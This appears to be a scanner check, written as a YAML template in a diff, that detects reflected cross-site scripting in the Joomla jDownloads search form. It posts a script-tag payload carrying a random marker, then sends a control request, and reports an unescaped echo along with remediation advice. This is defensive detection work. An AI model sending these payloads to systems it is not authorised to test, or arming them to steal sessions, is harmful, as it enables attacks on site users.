@@ -1,0 +1,116 @@
+# Joomla com_jdownloads component — reflected cross-site scripting in the search form (no CVE)
+#
+# A POST to the component's search.result task prints the jdsearchtext value back into the results page without
+# escaping it.
+#
+# Detection (QoD 75, category xss): a jdownloads page under /joomla or the web root (index.php?option=com_jdownloads)
+# must answer HTTP 200 naming jdownloads without echoing the request; the search POST with
+# jdsearchtext=<script>alert(/<random>/)</script> must then answer HTTP 200 with that script tag returned unescaped.
+# Control: the same POST with a plain jdsearchtext must reflect the marker without the markup.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_joomla_jdownloads_xss_vuln.nasl (GPL-2.0-only).
+# Improvement: random marker instead of document.cookie, a fingerprint gate and a control request.
+uid: dd0702ce-3213-4735-bba2-24944889d628
+name: "Joomla jDownloads search cross-site scripting"
+description: |
+  The search form of the jDownloads component for Joomla writes the jdsearchtext field into its results page without
+  escaping it, so a crafted form post runs script in the browser of the user who submits it.
+
+  The test checks that a jDownloads page is served, posts the search form with a jdsearchtext that is a script tag
+  carrying a random marker, and reports the server when the markup is returned unescaped. Nothing is stored on the
+  target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [joomla, jdownloads, php, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ m: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-l
+    action: set_var
+    var_name: l
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/joomla", ""]
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {status: 0, body: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {status: 0, body: ""}
+
+  - id: landing
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_jdownloads&x={{g.m}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: l
+
+  - id: probe
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php?option=com_jdownloads&Itemid=0&task=search.result"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "jdsearchtext=<script>alert(/{{g.m}}/)</script>&searchsubmit=Search&jdsearchintitle=1"
+    condition: 'l.status == 200 && type_of(l.body) == "string" && l.body.contains("jdownloads") && !l.body.contains(g.m)'
+    store_as: p
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php?option=com_jdownloads&Itemid=0&task=search.result"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "jdsearchtext={{g.m}}&searchsubmit=Search&jdsearchintitle=1"
+    condition: 'p.status == 200 && type_of(p.body) == "string" && p.body.contains("<script>alert(/" + g.m + "/)</script>")'
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let inj = "<script>alert(/" + g.m + "/)</script>";
+      let pb = if type_of(p.body) == "string" { p.body } else { "" };
+      let cb = if type_of(c.body) == "string" { c.body } else { "" };
+      #{ hit: p.status == 200 && pb.contains(inj) && c.status == 200 && !cb.contains(inj) && cb.contains(g.m) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Joomla jDownloads search cross-site scripting"
+        description: "The search results page returned the injected script markup from the jdsearchtext field unescaped, while a post with a plain value was reflected as text."
+        remediation: "Update the jDownloads component to a release that escapes the search text, or remove it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/index.php?option=com_jdownloads search reflected the injected script carrying the random marker unescaped"
+      stop: true
